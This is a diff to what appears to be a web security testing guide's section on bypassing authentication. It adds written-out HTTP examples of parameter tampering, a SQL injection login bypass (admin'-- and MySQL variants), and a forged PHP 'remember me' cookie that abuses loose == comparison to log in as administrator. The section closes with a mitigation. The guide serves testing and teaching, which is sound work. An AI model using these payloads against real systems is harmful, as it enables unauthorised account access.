@@ -34,27 +34,28 @@ There are several methods of bypassing the authentication schema that is used by
 
 Another problem related to authentication design is when the application verifies a successful log in on the basis of a fixed value parameters. A user could modify these parameters to gain access to the protected areas without providing valid credentials. In the example below, the "authenticated" parameter is changed to a value of "yes", which allows the user to gain access. In this example, the parameter is in the URL, but a proxy could also be used to modify the parameter, especially when the parameters are sent as form elements in a POST request or when the parameters are stored in a cookie.
 
-```html
-https://www.site.com/page.asp?authenticated=no
+A request to `/account?authenticated=no` is redirected to the login page, while the same request with `yes` returns the account page:
 
-raven@blackbox /home $nc www.site.com 80
-GET /page.asp?authenticated=yes HTTP/1.0
+```http
+GET /account?authenticated=yes HTTP/1.1
+Host: www.example.com
+User-Agent: curl/8.5.0
+Accept: */*
 
 HTTP/1.1 200 OK
-Date: Sat, 11 Nov 2006 10:22:44 GMT
-Server: Apache
-Connection: close
-Content-Type: text/html; charset=iso-8859-1
+Server: nginx/1.24.0 (Ubuntu)
+Date: Tue, 15 Dec 2026 16:03:09 GMT
+Content-Type: text/html; charset=UTF-8
+Transfer-Encoding: chunked
+Connection: keep-alive
+X-Powered-By: PHP/8.3.6
 
-<!DOCTYPE HTML PUBLIC "-//IETF//DTD HTML 2.0//EN">
-<HTML><HEAD>
-</HEAD><BODY>
-<H1>You Are Authenticated</H1>
-</BODY></HTML>
+<!DOCTYPE html>
+<html>
+<head><title>Account</title></head>
+<body><h1>You are authenticated</h1></body>
+</html>
 ```
-
-![Parameter Modified Request](images/08-basm-parammod.jpg)\
-*Figure 8.3-1: Parameter Modified Request*
 
 ### Session ID Prediction
 
@@ -63,57 +64,75 @@ Many web applications manage authentication by using session identifiers (sessio
 In the following figure, values inside cookies increase linearly, so it could be easy for an attacker to guess a valid session ID.
 
 ![Cookie Values Over Time](images/08-basm-sessid.jpg)\
-*Figure 8.3-2: Cookie Values Over Time*
+*Figure 8.3-1: Cookie Values Over Time*
 
 In the following figure, values inside cookies change only partially, so it's possible to restrict a brute force attack to the defined fields shown below.
 
 ![Partially Changed Cookie Values](images/08-basm-sessid2.jpg)\
-*Figure 8.3-3: Partially Changed Cookie Values*
+*Figure 8.3-2: Partially Changed Cookie Values*
 
 ### SQL Injection (HTML Form Authentication)
 
 SQL Injection is a widely known attack technique. This section is not going to describe this technique in detail as there are several sections in this guide that explain injection techniques beyond the scope of this section.
 
-![SQL Injection](images/08-basm-sqlinj.jpg)\
-*Figure 8.3-4: SQL Injection*
+If the application builds its login query by concatenating the input, such as `SELECT id FROM users WHERE username = '$username' AND password = '$hash'`, a username of `admin'--` comments out the password check and logs in as `admin`:
 
-The following figure shows that with a simple SQL injection attack, it is sometimes possible to bypass the authentication form.
+```http
+POST /login HTTP/1.1
+Host: www.example.com
+User-Agent: curl/8.5.0
+Accept: */*
+Content-Length: 37
+Content-Type: application/x-www-form-urlencoded
 
-![Simple SQL Injection Attack](images/08-basm-sqlinj2.gif)\
-*Figure 8.3-5: Simple SQL Injection Attack*
+username=admin%27--&password=anything
+
+HTTP/1.1 302 Found
+Server: nginx/1.24.0 (Ubuntu)
+Date: Tue, 15 Dec 2026 16:03:09 GMT
+Content-Type: text/html; charset=UTF-8
+Transfer-Encoding: chunked
+Connection: keep-alive
+X-Powered-By: PHP/8.3.6
+Set-Cookie: PHPSESSID=qpfdqihgsq3bv0u3l6gnl9aaui; path=/
+Expires: Thu, 19 Nov 1981 08:52:00 GMT
+Cache-Control: no-store, no-cache, must-revalidate
+Pragma: no-cache
+Location: /account
+```
+
+The same request with the username `admin` returns `401 Unauthorized`. MySQL needs a space after `--`, so use `admin'-- -` or `admin'#` there. See [Testing for SQL Injection](../11-Injection/01-SQL_Injection.md) for other payloads and techniques.
 
 ### PHP Loose Comparison
 
-If an attacker has been able to retrieve the application source code by exploiting a previously discovered vulnerability (for example, directory traversal), or from a web repository (Open Source Applications), it could be possible to perform refined attacks against the implementation of the authentication process. The example below is from phpBB 2.0.12, but the same class of bug applies to modern code that compares secrets or hashes with the loose `==` operator.
+If an attacker has been able to retrieve the application source code by exploiting a previously discovered vulnerability (for example, directory traversal), or from a web repository (Open Source Applications), it could be possible to perform refined attacks against the implementation of the authentication process. phpBB 2.0.12 had a well-known authentication bypass of this kind, and the same class of bug still appears in code that compares secrets or hashes with the loose `==` operator.
 
-In the following example (PHPBB 2.0.12 - Authentication Bypass Vulnerability), at line 2 the `unserialize()` function parses a user supplied cookie and sets values inside the `$sessiondata` array. At line 7, the user's MD5 password hash stored inside the back-end database (`$auto_login_key`) is compared to the one supplied (`$sessiondata['autologinid']`) by the user.
-
-```php
-1. if (isset($HTTP_COOKIE_VARS[$cookiename . '_sid'])) {
-2.     $sessiondata = isset($HTTP_COOKIE_VARS[$cookiename . '_data']) ? unserialize(stripslashes($HTTP_COOKIE_VARS[$cookiename . '_data'])) : array();
-3.     $sessionmethod = SESSION_METHOD_COOKIE;
-4. }
-5. $auto_login_key = $userdata['user_password'];
-6. // We have to login automagically
-7. if( $sessiondata['autologinid'] == $auto_login_key )
-8. {
-9.     // autologinid matches password
-10.     $login = 1;
-11.     $enable_autologin = 1;
-12. }
-
-```
-
-In PHP, a comparison between a string value and a `true` boolean value is always `true` (because the string contains a value), so by supplying the following string to the `unserialize()` function, it is possible to bypass the authentication control and log in as administrator, whose `userid` is 2:
+In the following example, a "remember me" cookie holds a JSON object with the user ID and a token. At line 3 the cookie is decoded into the `$cookie` array, and at line 6 the token stored for that user in the back-end database (`$user['remember_token']`) is compared to the one supplied by the user (`$cookie['token']`).
 
 ```php
-a:2:{s:11:"autologinid";b:1;s:6:"userid";s:1:"2";}  // original value: a:2:{s:11:"autologinid";s:32:"8b8e9715d12e4ca12c4c3eb4865aaf6a";s:6:"userid";s:4:"1337";}
+1. <?php
+2. if (isset($_COOKIE['remember'])) {
+3.     $cookie = json_decode($_COOKIE['remember'], true);
+4.     $user = find_user((int) $cookie['userid']);
+5.     // Log the user in automatically
+6.     if ($user && $cookie['token'] == $user['remember_token']) {
+7.         login($user);
+8.     }
+9. }
 ```
 
-Here is what changed in this string:
+In PHP, a loose comparison between a non-empty string and the boolean `true` is always `true`, so by supplying the following cookie, it is possible to bypass the authentication control and log in as administrator, whose `userid` is 2:
 
-1. `autologinid` is now a boolean set to `true`: this can be seen by replacing the MD5 value of the password hash (`s:32:"8b8e9715d12e4ca12c4c3eb4865aaf6a"`) with `b:1`
-2. `userid` is now set to the admin ID: this can be seen in the last piece of the string, where the regular user ID (`s:4:"1337"`) is replaced with `s:1:"2"`
+```text
+{"userid":2,"token":true}  // original value: {"userid":1337,"token":"8b8e9715d12e4ca12c4c3eb4865aaf6a"}
+```
+
+Here is what changed in this value:
+
+1. `token` is now the boolean `true` instead of the string `"8b8e9715d12e4ca12c4c3eb4865aaf6a"`.
+2. `userid` is now set to the admin ID: the regular user ID `1337` is replaced with `2`.
+
+Comparing the token with `hash_equals()` after checking that it is a string, or with the strict `===` operator, prevents this.
 
 ### PHP Magic Hashes
 
